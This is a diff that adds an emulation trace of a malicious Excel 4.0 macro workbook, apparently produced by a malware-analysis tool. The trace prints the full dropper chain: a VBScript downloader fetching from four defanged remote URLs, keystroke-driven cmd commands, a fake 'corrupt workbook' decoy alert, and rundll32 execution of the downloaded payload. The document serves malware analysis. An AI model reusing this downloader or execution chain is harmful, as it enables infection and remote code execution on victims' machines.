@@ -1,0 +1,38 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: JsccwgbH!B138
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: JsccwgbH!B138
+[... 17877 lines omitted ...]
+XLM:B185                                         , PartialEvaluation , WAIT(45000.0000231481+"00:00:01")
+[... 14056 lines omitted ...]
+XLM:B198                                         , HostAction        , EXEC("ex[p]lorer C:\Windows\System32\cm[d][.]exe")
+XLM:B199                                         , PartialEvaluation , WAIT(45000.0000694444+"00:00:01")
+[... 30857 lines omitted ...]
+XLM:B266                                         , HostAction        , FOPEN("C:\Users\Public\B1Zb.txt",3)
+XLM:B267                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","Bfr = ""hxxps[:]//dezautosam[.]ro/wp-crun.php""\nn7p = ""hxxps[:]//redcloud[.]com[.]my/wp-crun.php""")
+XLM:B268                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","qq0T = ""hxxps[:]//shmncbd[.]com/wp-crun.php""\nncPZ = ""hxxps[:]//slminvestonline[.]com/visitors.php""")
+XLM:B269                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","hasGSr = Array(Bfr,n7p,qq0T,ncPZ)\nDim tIMDNYs: Set tIMDNYs = CreateObject(""MSXML2.ServerXMLHTTP.6.0"")")
+XLM:B270                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","Function i3TZqFc(data):\ntIMDNYs.setOption(2) = 13056\ntIMDNYs.Open ""GET"",data,False")
+XLM:B271                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","tIMDNYs.Send\ni3TZqFc = tIMDNYs.Status\nEnd Function\nFor Each ZhTIF in hasGSr")
+XLM:B272                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","If i3TZqFc(ZhTIF) = 200 Then\nDim A45: Set A45 = CreateObject(""ADODB.Stream"")")
+XLM:B273                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","A45.Open\nA45.Type = 1\nA45.Write tIMDNYs.ResponseBody")
+XLM:B274                                         , HostAction        , FWRITE("C:\Users\Public\B1Zb.txt","A45.SaveToFile ""C:\Users\Public\GQ5iOFh.html"",2\nA45.Close\nExit For\nEnd If\nNext")
+XLM:B275                                         , HostAction        , FCLOSE("C:\Users\Public\B1Zb.txt")
+XLM:B276                                         , HostAction        , EXEC("ex[p]lorer C:\Windows\System32\cm[d][.]exe")
+XLM:B277                                         , PartialEvaluation , WAIT(45000.0000925926+"00:00:01")
+XLM:B278                                         , HostAction        , APP.ACTIVATE("C:\Windows\System32\cm[d][.]exe",false)
+XLM:B279                                         , HostAction        , APP.ACTIVATE("Administrator: C:\Windows\System32\cm[d][.]exe",false)
+XLM:B280                                         , HostAction        , SEND.KEYS("rename C:\Users\Public\B1Zb.txt E2PWQP[.]vbs\nexit\n",true)
+XLM:B281                                         , HostAction        , APP.ACTIVATE(,false)
+XLM:B282                                         , HostAction        , EXEC("ex[p]lorer[.]exe C:\Users\Public\E2PWQP[.]vbs")
+XLM:B283                                         , FullEvaluation    , WHILE(ISERROR(FILES(p&"GQ5iOFh.html"))) -> [false]
+XLM:B286                                         , HostAction        , FILE.DELETE("C:\Users\Public\E2PWQP[.]vbs")
+XLM:B287                                         , PartialEvaluation , WAIT(45000.0001157407+"00:00:02")
+XLM:B288                                         , HostAction        , ALERT("The workbook cannot be opened or repaired by Microsoft Excel because it is corrupt.")
+XLM:B289                                         , HostAction        , EXEC("ex[p]lorer C:\Windows\System32\cm[d][.]exe")
+XLM:B290                                         , PartialEvaluation , WAIT(45000.0001388889+"00:00:01")
+XLM:B291                                         , HostAction        , APP.ACTIVATE("C:\Windows\System32\cm[d][.]exe",false)
+XLM:B292                                         , HostAction        , APP.ACTIVATE("Administrator: C:\Windows\System32\cm[d][.]exe",false)
+XLM:B293                                         , HostAction        , SEND.KEYS("ru[n]dll32 C:\Users\Public\GQ5iOFh.html,DllRegisterServer\nexit\n",true)
+XLM:B294                                         , HostAction        , APP.ACTIVATE(,false)
+XLM:B295                                         , End               , CLOSE(FALSE)
